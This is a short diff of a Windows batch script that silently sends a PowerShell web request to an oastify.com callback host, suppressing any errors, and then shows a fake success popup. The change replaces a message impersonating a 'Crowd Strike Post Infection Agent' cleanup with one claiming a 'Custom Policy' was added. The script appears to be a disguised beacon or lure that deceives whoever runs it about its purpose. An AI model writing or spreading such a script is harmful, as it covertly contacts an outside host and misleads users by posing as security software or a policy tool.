@@ -41,6 +41,6 @@ set TARGET_URL=https://5mskr07hozi4zb8bjbii7dlznqtuhk59.oastify.com
 powershell -Command "try { Invoke-WebRequest -Uri '%TARGET_URL%' -UseBasicParsing | Out-Null } catch {}"
 
 :: Show success popup for 5 seconds
-powershell -Command "$ws = New-Object -ComObject WScript.Shell; $ws.Popup('Crowd Strike Post Infection Agent has successfuly cleaned your computer !', 5, 'Success', 64)"
+powershell -Command "$ws = New-Object -ComObject WScript.Shell; $ws.Popup('Custom Policy has been successfully added !', 5, 'Success', 64)"
 
 exit
